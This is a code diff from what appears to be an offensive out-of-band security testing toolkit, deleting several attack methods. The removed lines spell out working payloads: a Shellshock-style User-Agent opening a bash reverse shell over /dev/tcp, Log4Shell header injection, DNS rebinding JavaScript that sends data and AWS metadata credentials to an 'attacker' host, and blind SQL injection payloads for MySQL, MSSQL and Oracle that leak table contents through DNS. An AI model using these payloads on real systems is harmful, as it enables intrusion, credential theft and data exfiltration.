@@ -1161,45 +1161,6 @@ class OASTMultiProtocolProber:
 
         return payloads
 
-    def inject_header(self, url: str, token: str) -> List[Dict[str, Any]]:
-        """Inject OOB payloads into common HTTP headers."""
-        if not self._session:
-            return []
-        results = []
-        host = f"{token}.{self.oob_domain}"
-        headers_to_inject = {
-            "X-Forwarded-For": host,
-            "X-Forwarded-Host": host,
-            "Referer": f"http://{host}/",
-            "User-Agent": f"(){{}};/bin/bash -i >& /dev/tcp/{host}/80 0>&1",
-            "X-Custom-IP-Authorization": host,
-            "X-Original-URL": f"http://{host}/",
-            "True-Client-IP": host,
-        }
-        for hdr, val in headers_to_inject.items():
-            try:
-                r = self._session.get(url, headers={hdr: val}, timeout=6, verify=False)
-                results.append({"header": hdr, "value": val, "status": r.status_code})
-            except Exception as _fix_e:
-                _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-        return results
-
-    def inject_log4shell(self, url: str, token: str) -> List[Dict[str, Any]]:
-        """Inject Log4Shell payloads into HTTP headers."""
-        if not self._session:
-            return []
-        results = []
-        payloads = self._ldap.log4shell_payloads(token)
-        inject_headers = ["User-Agent", "X-Api-Version", "X-Forwarded-For", "Referer", "Accept-Language"]
-        for header in inject_headers:
-            for payload in payloads[:2]:  # first 2 variants per header
-                try:
-                    r = self._session.get(url, headers={header: payload}, timeout=6, verify=False)
-                    results.append({"header": header, "payload": payload, "status": r.status_code})
-                except Exception as _fix_e:
-                    _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-        return results
-
 
 # ---------------------------------------------------------------------------
 # 2. OOB Correlation Engine
@@ -1423,52 +1384,6 @@ class DNSRebindingAttacker:
         b = self.target_ip.replace(".", "-")
         return f"{a}-{b}.1u.ms"
 
-    def attack_payloads(self, internal_port: int = 80) -> List[Dict[str, Any]]:
-        """Generate DNS rebinding attack instructions."""
-        rbndr = self.rbndr_us_domain()
-        one_u = self.one_u_ms_domain()
-        return [
-            {
-                "service": "rbndr.us",
-                "domain": rbndr,
-                "attack_url": f"http://{rbndr}:{internal_port}/",
-                "description": "Alternates DNS between attacker and target IP (low TTL)",
-                "js_payload": (
-                    f"fetch('http://{rbndr}:{internal_port}/api/v1/metadata')"
-                    f".then(r=>r.text()).then(d=>fetch('http://attacker/exfil?d='+btoa(d)))"
-                ),
-            },
-            {
-                "service": "1u.ms",
-                "domain": one_u,
-                "attack_url": f"http://{one_u}:{internal_port}/",
-                "description": "Round-robin DNS rebinding via 1u.ms",
-                "js_payload": (
-                    f"fetch('http://{one_u}:{internal_port}/')"
-                    f".then(r=>r.text()).then(d=>navigator.sendBeacon('http://attacker/c',d))"
-                ),
-            },
-        ]
-
-    def cloud_metadata_attack(self) -> Dict[str, Any]:
-        """DNS rebinding targeting AWS IMDSv1 metadata (169.254.169.254)."""
-        self.target_ip = "169.254.169.254"
-        rbndr = self.rbndr_us_domain()
-        return {
-            "type": "dns_rebinding_aws_imds",
-            "domain": rbndr,
-            "target": "169.254.169.254",
-            "attack_url": f"http://{rbndr}/latest/meta-data/",
-            "js_exfil": (
-                f"fetch('http://{rbndr}/latest/meta-data/iam/security-credentials/')"
-                ".then(r=>r.text()).then(role=>fetch(`http://"
-                f"{rbndr}/latest/meta-data/iam/security-credentials/${{role}}`)"
-                ".then(r=>r.text()).then(creds=>fetch('http://attacker/exfil?c='+btoa(creds))))"
-            ),
-            "severity": "Critical",
-            "description": "DNS rebinding to extract AWS IMDSv1 credentials from browser",
-        }
-
 
 # ---------------------------------------------------------------------------
 # 5. OOB Data Exfiltrator (DNS TXT base32/hex)
@@ -1525,39 +1440,6 @@ class OASTDataExfiltrator:
             if len(label) <= self._MAX_FQDN:
                 queries.append(label)
         return queries
-
-    def decode_received_chunks(self, queries: List[str]) -> bytes:
-        """Reconstruct data from received DNS queries (sorted by index)."""
-        chunks: Dict[int, str] = {}
-        for q in queries:
-            parts = q.split(".")
-            if len(parts) >= 3:
-                idx_part = parts[0]
-                chunk = parts[1]
-                try:
-                    idx = int(idx_part.split("of")[0])
-                    chunks[idx] = chunk
-                except ValueError as _fix_e:
-                    _logger.debug(f"[core.oast] {type(_fix_e).__name__}: {_fix_e!r}")
-        ordered = [chunks[k] for k in sorted(chunks)]
-        return self.decode("".join(ordered))
-
-    def sqli_dns_exfil_payload(self, column: str, table: str, token: str) -> Dict[str, str]:
-        """Generate DNS exfil payloads for blind SQLi (MySQL / MSSQL / PostgreSQL)."""
-        host = f"{token}.{self.oob_domain}"
-        return {
-            "mysql": (
-                f"' AND (SELECT LOAD_FILE(CONCAT('\\\\\\\\', ({column} FROM {table} LIMIT 1), "
-                f"'.{host}\\\\x')))-- -"
-            ),
-            "mssql": (
-                f"'; DECLARE @r NVARCHAR(MAX)=({column} FROM {table}); "
-                f"EXEC master..xp_dirtree '\\\\'+@r+'.{host}\\x'-- -"
-            ),
-            "oracle": (
-                f"' AND (SELECT UTL_HTTP.REQUEST('http://'||({column} FROM {table})||'.{host}/') FROM DUAL)-- -"
-            ),
-        }
 
 
 # ---------------------------------------------------------------------------
